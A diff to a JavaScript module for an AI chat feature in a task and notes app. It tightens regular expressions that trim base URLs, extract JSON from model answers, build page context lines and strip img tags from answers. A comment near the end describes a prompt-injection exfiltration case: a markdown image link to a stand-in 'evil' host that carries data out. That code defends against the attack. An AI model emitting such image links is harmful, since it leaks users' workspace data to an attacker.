@@ -83,7 +83,7 @@
   /* -- web provider (fetch; PWA / browser / self-hosted builds) -- */
   const err = (code, message) => Object.assign(new Error(message), { code });
   const defOf = c => DEF[c.provider] || DEF.anthropic;
-  const base = c => (c.baseUrl || defOf(c).baseUrl).trim().replace(/\/+$/, "");
+  const base = c => (c.baseUrl || defOf(c).baseUrl).trim().replace(/(?<!\/)\/+$/, "");
   const modelOf = c => c.model || defOf(c).model;
   /* fetch with the configured request timeout (Settings → AI); a timeout is its own error */
   async function timedFetch(url, init) {
@@ -142,9 +142,9 @@
   }
   /** The JSON in a model answer: the whole text (a code fence stripped), else its first {…} or […] block, parsed safely (SafeJSON limits). → value or null */
   function extractJSON(s) {
-    s = String(s || "").trim().replace(/^```(?:json)?\s*|\s*```$/g, "");
+    s = String(s || "").trim().replace(/^```(?:json)?\s*|(?:(?<!\s)\s+)?```$/g, "");
     { const r = SJ.parse(s, { maxBytes: 4194304, maxDepth: 64 }); if (r.ok) return r.value; }
-    const m = s.match(/[[{][\s\S]*[\]}]/); if (m) { const r = SJ.parse(m[0], { maxBytes: 4194304, maxDepth: 64 }); if (r.ok) return r.value; }
+    const a = s.search(/[[{]/), z = Math.max(s.lastIndexOf("]"), s.lastIndexOf("}")); if (a >= 0 && z > a) { const r = SJ.parse(s.slice(a, z + 1), { maxBytes: 4194304, maxDepth: 64 }); if (r.ok) return r.value; }
     throw err("bad_json", IT("errJson"));
   }
   const webAdapter = Object.assign((input, o = {}) => webText(input, o).then(text => ({ text, truncated: false })), {
@@ -758,7 +758,7 @@
       .filter(x => x.s > 0).sort((a, b) => b.s - a.s).slice(0, n).map(x => x.p);
   }
   /** One page as a context line for the model: [p:id] title and the start of its text. */
-  const pageLine = p => `[p:${p.id}] Page "${p.title || "Untitled"}"${p.body ? "\n  text: " + String(p.body).replace(/\[\[[^\]]*\]\]/g, "").replace(/\s+/g, " ").slice(0, 500) : ""}`;
+  const pageLine = p => `[p:${p.id}] Page "${p.title || "Untitled"}"${p.body ? "\n  text: " + String(p.body).replace(/\[\[(?<!\[\[[^\]]*?\[\[)[^\]]*\]\]/g, "").replace(/\s+/g, " ").slice(0, 500) : ""}`;
   /** The chat's context for question q: related tasks and projects (contextBlock0) plus related pages. → {list, pages, text} */
   function contextBlock(q, src) {
     const pgs = retrievePages(q, src); const pageText = pgs.length ? `\nRelevant pages:\n${pgs.map(pageLine).join("\n")}` : "";
@@ -785,7 +785,7 @@
       if (k === "p") { const p = W.AFP && W.AFP.get && W.AFP.get(id); const tt = p ? String(p.title || "Untitled") : ""; return p ? String(html`<button type="button" class="chip btnchip afa-cite" data-act="nav" data-route="page-${p.id}" title="${tt}">${tt.slice(0, 40)}</button>`) : ""; }
       const t = S.tasks[id]; return t ? String(html`<button type="button" class="chip btnchip afa-cite" data-act="open" data-id="${t.id}" title="${t.title}">${t.title.slice(0, 40)}</button>`) : ""; });
     // rtc (SUP-02): a model answer never loads a remote image by itself (prompt-injected ![](https://evil/?d=…) exfiltration)
-    return W.TrellisSafe ? W.TrellisSafe.aiHTML(h) : h.replace(/<img\b[^>]*>/gi, "");
+    return W.TrellisSafe ? W.TrellisSafe.aiHTML(h) : h.replace(/<img\b(?<!<img\b[^>]*?<img\b)[^>]*>/gi, "");
   }
   /** Send a chat question with the workspace context and add the answer (or the error) to the conversation. */
   async function chatSend(q) {
